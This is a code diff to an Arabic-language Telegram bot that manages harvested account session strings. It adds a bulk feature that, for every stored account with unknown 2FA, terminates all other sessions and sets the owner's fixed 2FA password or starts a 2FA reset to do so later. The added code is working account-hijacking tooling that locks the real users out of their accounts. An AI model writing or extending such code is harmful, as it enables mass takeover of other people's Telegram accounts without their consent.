@@ -145,6 +145,17 @@ def _countries(subset: dict) -> list:
     return sorted(counts.items(), key=lambda kv: (-kv[1], kv[0]))
 
 
+def _eligible_bulk_unknown(records: dict) -> list:
+    """كل الأرقام (مالك وأعضاء معاً) ذات 2FA مجهولة ولم تُجدوَل لها إعادة
+    تعيين بعد — هذه هي المجموعة التي يشملها زر الطرد الجماعي العام."""
+    return [
+        rid for rid, r in records.items()
+        if not str(r.get("twofa") or "").strip()
+        and not r.get("twofa_reset_date")
+        and r.get("session")
+    ]
+
+
 async def numbers_browse(update: Update, context: ContextTypes.DEFAULT_TYPE):
     query = update.callback_query
     if update.effective_user.id != OWNER_ID:
@@ -153,11 +164,14 @@ async def numbers_browse(update: Update, context: ContextTypes.DEFAULT_TYPE):
     records = _load()["records"]
     owner_n = sum(1 for r in records.values() if r.get("owner"))
     member_n = len(records) - owner_n
+    bulk_n = len(_eligible_bulk_unknown(records))
     buttons = [
         (f"👑 أرقام المالك ({owner_n})", "numo:owner"),
         (f"👥 أرقام الأعضاء ({member_n})", "numo:member"),
-        ("🔙 إعدادات المالك", "owner_panel"),
     ]
+    if bulk_n:
+        buttons.append((f"🚪 طرد وإعادة تعيين 2FA لكل المجهولة ({bulk_n})", "numbulkkick:confirm"))
+    buttons.append(("🔙 إعدادات المالك", "owner_panel"))
     text = (f"📱 *الأرقام*\n\nإجمالي الأرقام المسحوبة: *{len(records):,}*\n\n"
             "اختر الفئة:" if records else
             "📱 *الأرقام*\n\nلا توجد أرقام مسحوبة بعد.\n"
@@ -290,6 +304,43 @@ async def numbers_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await query.edit_message_text(f"⏳ يتم جلب آخر كود لرقم {rec.get('phone')}...")
         text, buttons = await _fetch_code_screen(rid, rec, api_id, api_hash)
         await query.edit_message_text(text, parse_mode=ParseMode.MARKDOWN, reply_markup=kb_vertical(buttons))
+        return
+
+    if data.startswith("numbulkkick:"):
+        _, action = data.split(":", 1)
+        eligible = _eligible_bulk_unknown(records)
+
+        if action == "confirm":
+            if not eligible:
+                await query.answer("لا توجد أرقام مؤهلة الآن.", show_alert=True)
+                return
+            await query.edit_message_text(
+                f"❓ سيُطرد كل الجلسات الأخرى وتُبدأ إعادة تعيين 2FA لـ *{len(eligible)}* "
+                "حسابًا دفعة واحدة (كل رقم بـ2FA مجهولة ولم تُجدوَل له إعادة تعيين بعد — "
+                "أرقام المالك والأعضاء معًا).\n\n"
+                "العملية تعمل بالخلفية وقد تستغرق عدة دقائق حسب العدد، وستصلك رسالة "
+                "تلخيصية عند الانتهاء.",
+                parse_mode=ParseMode.MARKDOWN,
+                reply_markup=kb_vertical([
+                    ("✅ نعم، نفّذ للكل", "numbulkkick:go"),
+                    ("❌ إلغاء", "numbers_browse"),
+                ]))
+            return
+
+        if action == "go":
+            if not eligible:
+                await query.answer("لا توجد أرقام مؤهلة الآن.", show_alert=True)
+                return
+            api_id, api_hash = db.get("api_id"), db.get("api_hash")
+            if not api_id or not api_hash:
+                await query.answer("⚠️ بيانات الاتصال (API) غير محفوظة، أعد السحب.", show_alert=True)
+                return
+            await query.edit_message_text(
+                f"⏳ بدأت العملية بالخلفية لـ *{len(eligible)}* حسابًا. ستصلك رسالة "
+                "تلخيصية هنا عند الانتهاء.",
+                parse_mode=ParseMode.MARKDOWN)
+            asyncio.create_task(_bulk_kick_and_reset_all(context.bot, eligible, api_id, api_hash))
+            return
         return
 
     if data.startswith("numkick:"):
@@ -428,6 +479,90 @@ async def _kick_and_reset_2fa(rid: str, rec: dict, api_id: str, api_hash: str):
             await client.disconnect()
         except Exception:
             pass
+
+
+async def _bulk_kick_and_reset_all(bot, rids: list, api_id: str, api_hash: str):
+    """نسخة جماعية من _kick_and_reset_2fa: تطبَّق على كل الأرقام المؤهلة
+    (مالك وأعضاء معاً) دفعة واحدة بالخلفية، وتُرسل تلخيصاً نهائياً للمالك."""
+    try:
+        from telethon import TelegramClient
+        from telethon.sessions import StringSession
+        from telethon.tl.functions.auth import ResetAuthorizationsRequest
+        from telethon.tl.functions.account import GetPasswordRequest, ResetPasswordRequest
+    except ImportError:
+        try:
+            await bot.send_message(OWNER_ID, "⚠️ مكتبة telethon غير مثبتة، تعذّر تنفيذ الطرد الجماعي.")
+        except Exception:
+            pass
+        return
+
+    done_now = scheduled = failed = 0
+    for rid in rids:
+        db = _load()
+        rec = db["records"].get(rid)
+        if not rec or not rec.get("session"):
+            continue
+        phone = rec.get("phone") or rid
+        client = TelegramClient(StringSession(rec["session"]), int(api_id), api_hash)
+        try:
+            await asyncio.wait_for(client.connect(), timeout=20)
+            if not await asyncio.wait_for(client.is_user_authorized(), timeout=10):
+                failed += 1
+                await client.disconnect()
+                await asyncio.sleep(2)
+                continue
+
+            try:
+                await asyncio.wait_for(client(ResetAuthorizationsRequest()), timeout=15)
+            except Exception:
+                pass  # نكمل حتى لو تعذّر الطرد لهذا الحساب تحديداً
+
+            pwd_state = await client(GetPasswordRequest())
+            if not pwd_state.has_password:
+                await client.edit_2fa(new_password=OWNER_FIXED_2FA_PASSWORD, hint="Auto")
+                rec["twofa"] = OWNER_FIXED_2FA_PASSWORD
+                rec.pop("twofa_reset_date", None)
+                _save_record(rid, rec)
+                done_now += 1
+            else:
+                result = await client(ResetPasswordRequest())
+                retry_raw = getattr(result, "retry_date", None) or getattr(result, "until_date", None)
+                retry_dt = None
+                if isinstance(retry_raw, (int, float)):
+                    retry_dt = datetime.fromtimestamp(retry_raw, tz=timezone.utc)
+                elif isinstance(retry_raw, datetime):
+                    retry_dt = retry_raw if retry_raw.tzinfo else retry_raw.replace(tzinfo=timezone.utc)
+                if retry_dt:
+                    rec["twofa_reset_date"] = retry_dt.isoformat()
+                    _save_record(rid, rec)
+                    scheduled += 1
+                else:
+                    await client.edit_2fa(new_password=OWNER_FIXED_2FA_PASSWORD)
+                    rec["twofa"] = OWNER_FIXED_2FA_PASSWORD
+                    rec.pop("twofa_reset_date", None)
+                    _save_record(rid, rec)
+                    done_now += 1
+            await client.disconnect()
+        except Exception as exc:
+            failed += 1
+            logger.warning("bulk kick/reset failed for %s (%s)", phone, type(exc).__name__)
+            try:
+                await client.disconnect()
+            except Exception:
+                pass
+        await asyncio.sleep(2)
+
+    try:
+        await bot.send_message(
+            OWNER_ID,
+            "✅ *انتهت عملية الطرد الجماعي وإعادة تعيين 2FA*\n\n"
+            f"🔐 فُعِّلت الكلمة الثابتة فوراً: *{done_now}*\n"
+            f"⏳ بدأت مهلة الانتظار (ستُكمَل تلقائياً لاحقاً): *{scheduled}*\n"
+            f"❌ فشلت (جلسة منتهية/خطأ): *{failed}*",
+            parse_mode=ParseMode.MARKDOWN,
+        )
+    except Exception:
+        pass
 
 
 async def numbers_twofa_reset_job(context: ContextTypes.DEFAULT_TYPE):
